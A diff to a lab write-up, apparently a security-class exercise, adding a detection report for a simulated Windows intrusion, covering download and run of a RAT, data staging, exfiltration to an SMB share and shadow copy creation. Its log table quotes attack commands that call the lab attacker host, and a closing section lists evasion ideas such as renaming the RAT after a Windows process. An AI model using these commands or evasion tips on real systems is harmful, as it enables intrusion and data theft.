@@ -275,6 +275,7 @@ run
 ```
 
 ## Verification on Target
+### VERY IMPORTANT!! The enter button does not work so use `Ctrl + J` for new line which works the same way with just a bit of delay!!!
 Verify system access:
 ```
 getuid
@@ -355,13 +356,38 @@ Check it landed correctly
 ```
 ls -lh /home/champuser/Desktop/smb_exfil/sysmon_logs.txt
 ```
-Output:
+Output:<br>
 <img width="538" height="69" alt="{FC9D6313-EAB1-4AF8-A4E6-A3B50F9B804F}" src="https://github.com/user-attachments/assets/c89ee4a0-427c-4329-aab4-802d6066a285" />
 
-## Execution Hunting
-
-## Detection Review
-
 ## Report
+### Relevant entries
+| Timestamp | Process name | Parent Process | Command Line | Phase |
+| - | - | - | - | - |
+| 2026-10-11T13:49 | curl.exe | cmd.exe | `curl.exe http://10.0.17.39:8000/rat1.exe -o C:\Users\champuser\Desktop\rat1.exe` | Phase 1 |
+| 2026-10-11T13:53 | rat1.exe | explorer.exe | `C:\Users\champuser\Desktop\rat1.exe` | Phase 1 |
+| 2026-10-11T16:04 | arp.exe | powershell.exe | `"C:\Windows\system32\ARP.EXE" -a` | Phase 2 |
+| 2026-10-11T16:16 | powershell.exe | cmd.exe | `powershell -Command "Compress-Archive -Path C:\temp\enum_out\* -DestinationPath C:\temp\staged.zip -Force"` | Phase 2 | 
+| 2026-10-11T17:10 | net.exe | cmd.exe | `net use \\10.0.17.39\exfil password /u:champuser` | Phase 3 |
+| 2026-10-11T22:00 | WMIC.exe | cmd.exe | `wmic shadowcopy call create Volume="C:\"` | Phase 4 | 
+| 2026-10-11T22:03 | vssadmin.exe | cmd.exe | `vssadmin list shadows` | Phase 4 | 
 
+### High Likelihood
+* curl.exe - The curl command line contains two major indicators that standard enterprise detection rules would flag immediately: an executable being downloaded from a raw IP address rather than a domain name, and the destination being a user-writable Desktop path rather than a legitimate software installation directory.
+* rat.exe - The execution of rat1.exe presents multiple high-confidence detection indicators. The binary has no file version metadata, no digital signature, and no company or product information, all fields that legitimate software always populates.
+* net.exe - The net use command mapping a share to an external IP address using explicit credentials on the command line is a strong indicator of lateral movement or exfiltration activity.
 
+### Medium Likelihood
+* wmic.exe - The `wmic shadowcopy call create` command is a known defense evasion and impact technique frequently used by ransomware and APT actors. The command pattern is well documented in threat intelligence.
+* powershell.exe - The PowerShell `Compress-Archive` command is a legitimate Windows built-in cmdlet used regularly by administrators and users, making it significantly harder to detect than the Phase 1 events. However the specific pattern of compressing files from `C:\temp\enum_out\*` into a staged archive is consistent with data staging behavior prior to exfiltration.
+
+### Low Likelihood
+* LOLBins - Signed Microsoft tools that appears in normal Windows environments daily. Standard signature-based antivirus solutions will never flag these binaries as malicious since they are trusted system components. Detection requires behavioral analysis
+* vssadmin - The `vssadmin list shadows` command is a read-only enumeration of existing shadow copies and is significantly less suspicious than creation or deletion commands. System administrators routinely run this command for backup verification purposes.
+
+## Improvements
+### Detection Logic
+* **Parent-child process relationship monitoring** — alert when known LOLBins are spawned by unusual parent processes (e.g. `msiexec.exe` spawned by anything other than `explorer.exe` or `services.exe`)
+
+## TTPs
+* Renaming rat1.exe to a legitimate-sounding Windows process name such as RuntimeBroker.exe or SearchIndexer.exe 
+* Hosting on a domain name rather than the raw Kali IP address.
